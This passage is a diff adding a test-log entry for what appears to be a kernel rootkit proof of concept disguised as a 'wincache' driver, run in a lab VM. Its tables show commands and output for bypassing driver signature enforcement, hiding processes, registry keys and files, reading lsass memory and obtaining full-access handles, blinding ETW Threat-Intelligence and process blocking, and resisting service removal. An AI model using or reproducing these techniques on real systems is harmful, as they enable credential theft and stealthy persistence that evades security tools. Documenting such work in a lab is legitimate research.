@@ -808,3 +808,54 @@ unload it.
   exception was not caught. Replaced with `MmIsAddressValid` + qword reads (no fault at
   all); the scan then found the handle on the first tick (`etwErr=0`). Two minidumps
   from that build are still under `C:\Windows\Minidump` in the VM (not in the repo).
+
+## 2026-12-24 revalidation - rebuilt toolchain + hardened control device
+
+Same UMBRA-LAB VM (Windows 11 build 26300.10251), all artifacts rebuilt on the host
+with the new `scripts/vsenv.ps1` (MSVC 14.52.37025, WDK 10.0.26100.0, driver signed
+with the existing `CN=WraithCache Dev Test` cert thumbprint `AFDA5E77...`), loaded
+through `DseLoaderP.exe --svc wincache_km` after `poc_setup.ps1`. `poc_setup.ps1`
+service path, `testsigning` No (DSE bypassed by PSKD64), Sysmon present.
+
+| step | reading |
+|---|---|
+| `DseLoaderP.exe --svc wincache_km` | PSKD64 started, DSE disabled, `sc start wincache_km` OK, DSE restored, loader cleaned up; `sc query` RUNNING |
+| State=0, `DevOn` absent, `kmprobe` | `IOCTL_OPEN_FAIL=2`, `AUX_OPEN_FAIL=2`, `CID_OPEN_FAIL=2` (no device - default) |
+| `DevOn=1`, elevated `kmprobe` | `KM_STATUS enabled=0 deny=1 linksOff=0x0 hidden=0 polLoaded=1 filter=1 regcb=0 objcb=0 dev=1` with the new `0x22A0xx` codes |
+| `DevOn=1`, elevated `devlist try` | `OPEN \.\WincacheKm OK (err=0)`, `OPEN \.\wincachekm OK (err=0)` |
+| `DevOn=1`, standard user (`wcstd`) `kmprobe` | `IOCTL_OPEN_FAIL=5`, `AUX_OPEN_FAIL=5`, `CID_OPEN_FAIL=5` (ACCESS_DENIED) |
+| `DevOn=1`, standard user `devlist try` | `OPEN \.\WincacheKm FAIL (err=5)` both spellings |
+| `DevOn=0` | `devlist try` err=2, `kmprobe` `IOCTL_OPEN_FAIL=2` (device + symlink gone within the 250 ms tick) |
+| State=1 + `wincache_dummy.exe` | `tasklist` empty for wincache, `PROC_DUMMY_VISIBLE=0`, `NT_PROC_DUMMY_VISIBLE=0`, `KM_STATUS ... hidden=1 filter=1 regcb=1 objcb=1`, `KM_OB hiddenPid=660`, `KM_CIDF found=1 thHid=1`, `REG_SVC_KEY_VISIBLE=0`, `FILE_OPEN_OK=0 err=2`, `REGVAL_SECRET_QUERY_RC=2` |
+| State=0 | everything visible again: `PROC_DUMMY_VISIBLE=1`, `REG_SVC_KEY_VISIBLE=1`, `FILE_OPEN_OK=1`, tasklist shows dummy, file dir back |
+| `wcchan serve -read lsass 0 16` (DevOn=0) | `cmd2 ... st2=0x0 got=16`, `4D 5A 90 00 ...`, `CHAN_ASC="MZ.............."` |
+| `wcchan serve -hget lsass` | `cmd3 ... HGET st=0x0 access=0x1FFFFF handle=0x168`, `CHAN_RPM=1 err=0 MZ` |
+| `kmprobe --read lsass 0 16` (DevOn=1) | `READ pid=892 base=0x7FF79B4C0000 st=0x0 got=16`, `READ_ASC="MZ.............."` |
+| `kmprobe --hget lsass` | `HGET pid=892 st=0x0 access=0x1FFFFF handle=0xC8`, `HGET_NAME ... lsass.exe` |
+| `EtwTiOn=1` | `etw=1 etwErr=0 etwEn=1 etwVar=0xFFFFF8058ACFFD78 etwEntry=0xFFFFA809C1EFFF00 etwGuid=0xFFFFA809C1766BB0 etwHandle=0x0` |
+| `EtwTiOn=0` | `etw=0 etwEn=1 etwHandle=0xFFFFA809C1EFFF00` (same ETW_REG_ENTRY), `whoami` OK |
+| `BlindOn=1` + `BlockProcs=wincache_dummy.exe` | start of dummy succeeds, `blkP=0`; `KM_STATUS ... blind=1 bmask=0x0 berr=0` |
+| `BlindOn=0` | dummy start refused, `blkP=1`, `blind=0` |
+| `SelfProtect=1` | `selfp=1`, `sc stop wincache_km` -> **1052**, `reg delete` service key -> access denied |
+| State=0 then `sc stop` / `sc delete` | stop OK (exit 0), service deleted (`sc query` 1060), `fltmc filters` has no wincache filter, no new event 41/1001 after the load |
+
+Device hardening rows match `docs/DEVICE_SECURITY.md`. Note: `>nul` redirection inside
+scripts launched through `VBoxManage guestcontrol` returns cmd's "input redirection not
+supported" error and skips the line - the poc `.cmd` files were replayed command by
+command for this run. Cleanup: `wcstd` user deleted, test `.cmd` copies deleted.
+
+Second pass on the same reload (State=1, `DevOn=1`, `ppltest.exe` = copy of
+`PING.EXE`, running `-n 60 127.0.0.1`):
+
+| step | reading |
+|---|---|
+| `ProtectImages=ppltest.exe`, `ProtectLevel=0x61`, `ProtectSig=0x62`, `ProtectSec=0xc` | `kmprobe --ppl 1912` -> `PPL pid=1912 ok=1 prot=0x61 sig=98 sec=12`, `KM_STATUS ... ppl=1 pplOff=0x5FA` |
+| `kmprobe --pid 1912` | `PROTECTED_PID=1912 OPEN_TERMINATE_OK=0 err=5` |
+| `StealImages=ppltest.exe` | `kmprobe --tok 1912` -> `TOK_TOKEN_FAIL=5` (SYSTEM token not openable), `KM_STATUS ... tok=1 tokOff=0x248` |
+| `WfpOn=1` alone (no `WfpApps`) | `KM_WFP on=0 filters=0` - `KmWfpInstall` needs the app list, silent no-op |
+| `WfpApps=C:\UmbraLab\km\t_wfp.exe`, `WfpPort=443` | `KM_WFP on=1 filters=2 err=0x0 apps=1` |
+| `WfpOn=0` | `KM_WFP on=0 filters=0 err=0x0 apps=1` |
+
+Cleanup after the pass: `State=0` -> `sc stop wincache_km` (exit 0) -> `sc delete`
+(1060 on query), `fltmc filters` clean, `ppltest` gone, `wc_r2.cmd` deleted. Event log:
+no new `41`/`1001` after the 12:14:02 boot entry recorded before the run.
